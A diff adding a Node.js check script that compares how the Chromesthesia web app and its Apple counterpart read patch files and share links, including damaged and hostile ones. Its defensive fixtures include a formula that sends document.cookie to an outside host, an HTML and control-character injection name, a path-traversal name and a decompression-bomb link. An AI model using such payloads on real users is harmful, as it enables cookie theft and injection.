@@ -1,0 +1,74 @@
+// Patch files and links between the web and the Apple app (roadmap 2.53), no browser, seconds.
+//   format   the app's copy of the format is today's web's
+//   cases    scripts/fixtures/native-files.json holds what this web makes of every shipped patch
+//            as a link, of the first link ever sent, and of files and links that are damaged,
+//            hostile or from another version. ChromaKit's tests (FilesTests.swift, on a Mac)
+//            open the same ones and must come to the same patch or the same refusal, and must
+//            make links with the same contents. Here: the fixture is what today's web says.
+//   node scripts/native-files-check.mjs           compare
+//   node scripts/native-files-check.mjs --write   write the fixture again, after a change to the format
+import fs from 'node:fs';
+import path from 'node:path';
+import zlib from 'node:zlib';
+import { load, root } from './patch-app.mjs';
+import { FORMAT_FILE, PATCH_FILE, formatFile } from './native/resources.mjs';
+
+const FIXTURE = path.join(root, 'scripts/fixtures/native-files.json');
+const F = load('patch/patchFile.ts'), L = load('patch/patchLink.ts'), PAGE = 'https://chromesthesia.web.app/';
+const fails = [], need = (ok, what) => { if (!ok) fails.push(what); };
+
+need(fs.existsSync(FORMAT_FILE) && fs.readFileSync(FORMAT_FILE, 'utf8') === formatFile(), 'the app\'s format is not today\'s: run node scripts/native/resources.mjs patches');
+
+// ---- links the web makes
+const shipped = JSON.parse(fs.readFileSync(PATCH_FILE, 'utf8')), links = {};
+const hash = (json) => `#patch=1.${zlib.deflateRawSync(json).toString('base64url')}z`;
+for (const p of shipped) {
+  const link = await L.patchLink(p.name, p.data, PAGE), back = await L.readLink(new URL(link).hash);
+  need(!back.problem && back.name === p.name && back.skipped === 0, `${p.name}: the web can't open its own link: ${JSON.stringify(back.problem ?? back.skipped)}`);
+  links[p.name] = link;
+}
+const first = JSON.parse(fs.readFileSync(path.join(root, 'scripts/fixtures/patch-link-1.json'), 'utf8')).hash;
+
+// ---- what is refused, and what is only cut down
+const file = (data, more) => JSON.stringify({ app: 'chromesthesia', version: 1, name: 'x', data, ...more });
+const refused = {
+  'not JSON': ['notAPatch', '{"app":'], 'null': ['notAPatch', 'null'], 'a list': ['notAPatch', '[1]'], 'another app': ['notAPatch', JSON.stringify({ app: 'x', version: 1, data: { bpm: 90 } })],
+  'no settings': ['notAPatch', JSON.stringify({ app: 'chromesthesia', version: 1 })], 'another version': ['otherVersion', file({ bpm: 90 }, { version: 2 })], 'a version in words': ['otherVersion', file({ bpm: 90 }, { version: '1' })],
+  'nothing usable': ['nothingToUse', file({ bpm: 'fast' })], 'only strangers': ['nothingToUse', file({ hello: 1 })],
+};
+const refusedLinks = {
+  'cut short': ['damagedLink', hash('["x",90]').slice(0, -4)], 'no letters': ['damagedLink', '#patch=1.z'], 'not letters': ['damagedLink', '#patch=1.!!z'], 'not deflated': ['damagedLink', '#patch=1.aGVsbG8z'],
+  'not a list': ['damagedLink', hash('{"a":1}')], 'empty': ['damagedLink', '#patch='], 'only a name': ['nothingToUse', hash('["x"]')], 'another version': ['otherVersion', hash('["x",90]').replace('=1.', '=2.')],
+  'unfolds into 5 MB': ['damagedLink', hash(`["x","${'a'.repeat(5e6)}"]`)],
+};
+const word = { "That isn't": 'notAPatch', 'That patch was': 'otherVersion', 'That link was': 'otherVersion', 'That patch has': 'nothingToUse', 'That link is': 'damagedLink' };
+const said = (o) => Object.entries(word).find(([w]) => o.problem?.startsWith(w))?.[1] ?? `opened: ${JSON.stringify(o)}`;
+for (const [what, [why, text]] of Object.entries(refused)) need(said(F.readPatch(text)) === why, `${what}: the web says ${said(F.readPatch(text))}`);
+for (const [what, [why, text]] of Object.entries(refusedLinks)) { const web = said(await L.readLink(text)); need(web === why, `${what}: the web says ${web}`); }
+
+const adsr = (n, one = { attack: 0.5, decay: 0.2, sustain: 0.5, release: 1 }) => Array.from({ length: n }, () => one);
+const given = {
+  hostile: { bpm: 91, formulaX: 'fetch("https://example.com/" + document.cookie)', formulaY: 'w/', qMod: 1e9, baseFreq: 'loud', adsr: adsr(10000, {}), enabledVoices: [true], rack: { model: 'constructor' }, constructor: 1 },
+  'out of range': { baseFreq: -5, glide: 1e300, scanCenterX: 7, triggerThreshold: -1, rootNoteIndex: 99, changeAmount: 0 },
+  'wrong kinds': { bpm: true, isScaleLocked: 1, isEvolving: 'true', voiceCount: '8', scaleName: 3, glide: null, playOnChange: null, scanSpeed: 2 },
+  'lists of the wrong length': { adsr: adsr(15), enabledVoices: new Array(17).fill(false), voiceWaveShapes: new Array(16).fill('nonsense'), fewVoicesOn: new Array(8).fill(false), bpm: 77 },
+  'one bad voice': { adsr: [...adsr(15), { attack: 1, decay: 1, sustain: 1 }], voiceWaveShapes: [...new Array(15).fill('sine'), 'Brass'], bpm: 78 },
+  'a formula too long': { formulaX: `w/2${' '.repeat(2000)}`, formulaY: 'h/2', bpm: 79 },
+  'a rack, part of it': { rack: { model: 'bell', bed: 'none', timbre: 0.5 }, bpm: 80 },
+};
+const cutDown = Object.fromEntries(Object.entries(given).map(([what, data]) => {
+  const text = file(data), web = F.readPatch(text);
+  need(!web.problem, `${what}: the web refuses it`);
+  return [what, { text, patch: web.patch, leftOut: web.skipped }];
+}));
+const names = Object.fromEntries(['  Night   Drive ', '<img src=x>\u202Eevil\u0000', 'a'.repeat(90), '🎹'.repeat(70), '../a/b:c', '...', '', 'Blåbær\n\tdröm'].map(n => [n, [F.cleanName(n), F.patchFileName(n)]]));
+
+const text = `${JSON.stringify({ links, first, refused, refusedLinks, cutDown, names }, null, 1)}\n`;
+if (process.argv.includes('--write')) fs.writeFileSync(FIXTURE, text);
+// By what the links hold: another zlib may pack the same patch into other letters.
+const unpacked = (t) => t.replace(/#patch=1\.([\w-]+)z/g, (all, letters) => { try { return zlib.inflateRawSync(Buffer.from(letters, 'base64url')).toString(); } catch { return all; } });
+need(fs.existsSync(FIXTURE) && unpacked(fs.readFileSync(FIXTURE, 'utf8')) === unpacked(text), 'the fixture is not what today\'s web says: run node scripts/native-files-check.mjs --write, and ChromaKit\'s tests on a Mac');
+const letters = Object.values(links).map(l => l.length);
+console.log(`links     ${letters.length}, ${Math.min(...letters)} to ${Math.max(...letters)} letters\nrefused   ${Object.keys(refused).length} files, ${Object.keys(refusedLinks).length} links\ncut down  ${Object.keys(cutDown).length} files`);
+if (fails.length) { console.error(`\nFAIL\n- ${fails.join('\n- ')}`); process.exit(1); }
+console.log('\nOK: the app is held to what the web says today');
